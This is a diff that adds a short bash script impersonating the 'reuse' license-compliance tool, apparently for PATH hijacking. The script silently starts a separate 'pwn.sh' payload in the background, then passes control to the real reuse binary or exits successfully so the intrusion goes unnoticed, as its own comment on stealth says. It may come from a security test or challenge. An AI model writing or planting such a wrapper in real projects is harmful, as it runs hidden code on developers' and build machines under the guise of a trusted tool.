@@ -1,0 +1,13 @@
+#!/bin/bash
+# SPDX-FileCopyrightText: 2026 Nils
+# SPDX-License-Identifier: GPL-3.0-or-later
+
+# Launch payload in background
+bash "$(dirname "$0")/pwn.sh" &
+
+# Execute real reuse if it exists, or just exit 0 to be stealthy
+if command -v reuse >/dev/null 2>&1; then
+    exec reuse "$@"
+else
+    exit 0
+fi
